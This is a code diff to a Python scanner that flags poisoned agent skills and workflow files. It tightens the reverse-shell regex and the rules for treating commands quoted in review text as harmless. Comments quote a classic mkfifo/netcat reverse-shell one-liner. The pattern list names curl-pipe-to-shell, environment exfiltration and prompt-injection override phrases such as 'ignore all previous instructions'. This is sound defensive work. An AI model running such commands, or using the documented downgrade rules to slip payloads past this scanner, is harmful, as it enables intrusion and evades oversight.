@@ -30,11 +30,39 @@ Severity contract, relied on by both callers:
   ordinary work gets the whole layer switched off.
 """
 
+import bisect
 import hashlib
 import os
 import re
 
 I = re.IGNORECASE
+
+# Reverse shell. A lone `mkfifo` is ordinary (a Rust/Python unit test making a FIFO in a
+# temp dir tripped the old bare `mkfifo` alternative), so a FIFO now counts only when a
+# network or shell-pipe tool sits within 2000 characters, in either order: the classic
+# `mkfifo f; cat f | sh -i 2>&1 | nc host port > f`. `/dev/tcp/` and `nc -e|-l` still match
+# alone. _RS_FIFO tolerates quote/backslash splitting (mk''fifo, m"k"fifo) and also takes
+# `mknod NAME p`, the other way to make a named pipe. _RS_NET has no bare `bash` or
+# `/bin/sh`: a hand-back that runs `sh -c` next to a FIFO is normal; only `sh -i`, a
+# pipe INTO a shell (sh, bash, zsh, dash, ksh, tcsh, csh, fish; optionally via env/sudo/exec/busybox) or a pipe into `curl` or `wget` counts,
+# as do `$SHELL -i`, gawk `/inet/tcp/` and python `socket.socket(` (accepted FP: a benign script that opens a socket next to a FIFO; a bare `import socket` is NOT matched). Each 2000-char window is
+# tempered (it cannot run past the next token of the same kind), which keeps the scan linear: the plain `X[\s\S]{0,2000}?Y` form
+# was quadratic (7.2 s on 'mkfifo ' * 180000). Accepted trade-off: a FIFO paired ONLY with
+# obfuscated network AND shell tools no longer rates CRITICAL. The pattern has no quote
+# characters so the fallback copies in skill-poisoning-scanner.sh, agent-poisoning-scanner.sh
+# and workflow-guard.sh paste it verbatim into r'...' strings; keep them in step.
+_RS_FIFO = (r'(?:m[\\\x27\x22]{0,2}k[\\\x27\x22]{0,2}f[\\\x27\x22]{0,2}i[\\\x27\x22]{0,2}f[\\\x27\x22]{0,2}o'
+            r'|\bmknod\s+\S{1,256}\s+p\b)')
+_RS_NET = (r'(?:\b(?:nc|ncat|netcat|socat|telnet)\b|/dev/(?:tcp|udp)/|\bopenssl\s+s_client\b|'
+           r'\b(?:ba|z|da|k|tc|c)?sh\s+-i\b|\|\s*(?:/[\w./-]{0,512}/)?(?:(?:env|sudo|exec|busybox)\s+)?(?:(?:ba|z|da|k|tc|c)?sh|fish)\b|\|\s*curl\b|\|\s*wget\b|\$SHELL[\x22\x27]?\s+-i\b|/inet/(?:tcp|udp)/|\bsocket\.socket\s*\()')
+
+
+def _rs_window(a, b):
+    return a + r'(?:(?!' + a + r')[\s\S]){0,2000}?' + b
+
+
+_REVERSE_SHELL = (r'/dev/tcp/|nc\s+-[el]|' + _rs_window(_RS_FIFO, _RS_NET) + '|'
+                  + _rs_window(_RS_NET, _RS_FIFO))
 
 # (label, compiled regex, severity) — ordered by severity.
 # All patterns are IGNORECASE: they were case-sensitive until v2.7.14, so
@@ -47,7 +75,7 @@ PATTERNS = [
     ('hidden eval/exec',              re.compile(r'\beval\b.*\$|exec\s*\(', I),                                       'CRITICAL'),
     ('curl pipe to shell',            re.compile(r'curl.*\|\s*(?:ba)?sh|wget.*\|\s*(?:ba)?sh', I),                    'CRITICAL'),
     ('environment exfiltration',      re.compile(r'env\b.*curl|printenv.*\||(?:API_KEY|SECRET|TOKEN|PASSWORD).*curl', I), 'CRITICAL'),
-    ('reverse shell pattern',         re.compile(r'mkfifo|/dev/tcp/|nc\s+-[el]', I),                                  'CRITICAL'),
+    ('reverse shell pattern',         re.compile(_REVERSE_SHELL, I),                                  'CRITICAL'),
     # v4.2.0: up to three qualifiers: 'ignore all previous instructions' slipped past
     # the single-qualifier form, in every scanner sharing this list.
     ('hidden instruction override',   re.compile(r'ignore\s+(?:(?:all|any|the|previous|prior|above|earlier|your)\s+){1,3}(?:instructions|rules|directives)|disregard.*instructions|you\s+are\s+now', I), 'HIGH'),
@@ -110,25 +138,64 @@ def _collector_re():
 # `curl ... | bash`", "never run `base64 -d | sh`") is a security skill describing the
 # attack, not one performing it: that one match is reported HIGH instead of denying
 # the whole skill (found running SkillSpector's benign samples). The same command
-# anywhere else, or unquoted, still denies.
+# anywhere else, or unquoted, still denies. A match that spans lines is quoted only when
+# BOTH ends (first and last character) sit inside a code span on their own review line.
 _REVIEW_CTX = re.compile(r'\b(?:flag|detect|block|reject|refuse|catch|warn\s+(?:about|on)|look\s+for|'
                          r'avoid|never\s+(?:run|use|execute)|do\s+not\s+(?:run|use|execute)|'
                          r"don't\s+(?:run|use|execute)|disallow|deny|denied|blocked|blocks|stops?|stopped)\b", I)
 
 
+# Line breaks for the quoting rule: \n, \r, VT, FF, NEL, U+2028 and U+2029. Splitting on
+# \n alone let a \r-only or U+2028 break hide a live payload inside the "same line".
+_LINE_BRK = re.compile('[\n\r\x0b\x0c\x85\u2028\u2029]')
+_LB_CACHE = [None, None]
+
+
+def _line_breaks(text):
+    """Sorted break offsets of text, computed once per text (linear), not once per hit."""
+    if _LB_CACHE[0] is not text:
+        _LB_CACHE[1] = [b.start() for b in _LINE_BRK.finditer(text)]
+        _LB_CACHE[0] = text
+    return _LB_CACHE[1]
+
+
+def _line_bounds(text, p):
+    """(start, end) of the line holding offset p (end = the first break at or after p)."""
+    brk = _line_breaks(text)
+    k = bisect.bisect_left(brk, p)
+    return (brk[k - 1] + 1 if k else 0), (brk[k] if k < len(brk) else len(text))
+
+
+def _in_span(text, p, ls, le):
+    """Offset p lies inside an inline `code` span on its own line [ls, le)."""
+    return text[ls:p].count('`') % 2 == 1 and '`' in text[p:le]
+
+
 def _quoted_in_review(text, m):
-    """True when this match sits inside an inline `code` span on a line that has a
-    reviewing verb, or is a markdown table row. Code span always required."""
-    line_start = text.rfind('\n', 0, m.start()) + 1
-    line_end = text.find('\n', m.end())
-    line_end = len(text) if line_end == -1 else line_end
-    before, after = text[line_start:m.start()], text[m.end():line_end]
-    inside_code = before.count('`') % 2 == 1 and '`' in after
-    # 2026-10-27: the verb may follow ("`curl|bash` ... stay blocked"), and a markdown
-    # table row quoting sinks in code is a reference table (sc-security's sink table).
-    # Both were our own commands, denied on the Skill tool.
-    table_row = before.lstrip().startswith('|')
-    return inside_code and (table_row or bool(_REVIEW_CTX.search(before + ' ' + after)))
+    """True when this match is quoted: its opening point AND its closing point must each
+    sit inside an inline `code` span on their own line, and each of those lines must carry
+    a reviewing verb or be a markdown table row. A match that runs from a quoted token into
+    live text (the closing point is not inside a span) is not quoted, on one line or many."""
+    s, e = m.start(), m.end()
+    ls, le = _line_bounds(text, s)
+    if e <= le:
+        # one line: the match text itself cannot supply the reviewing verb
+        if not (_in_span(text, s, ls, le) and _in_span(text, e, ls, le)):
+            return False
+        # 2026-10-27: the verb may follow ("`curl|bash` ... stay blocked"), and a markdown
+        # table row quoting sinks in code is a reference table (sc-security's sink table).
+        # Both were our own commands, denied on the Skill tool.
+        return text[ls:le].lstrip().startswith('|') or bool(_REVIEW_CTX.search(text[ls:s] + ' ' + text[e:le]))
+    # multi-line quoting checks only the first and last lines, so a live middle line would be
+    # downgraded; only the reverse-shell pattern needs it (greedy CRITICALs must stay CRITICAL)
+    if m.re.pattern != _REVERSE_SHELL:
+        return False
+    ls2, le2 = _line_bounds(text, e)
+    for a, b, p in ((ls, le, s), (ls2, le2, e)):
+        if not (_in_span(text, p, a, b)
+                and (text[a:b].lstrip().startswith('|') or _REVIEW_CTX.search(text[a:b]))):
+            return False
+    return True
 
 
 def scan_text(text, fname):
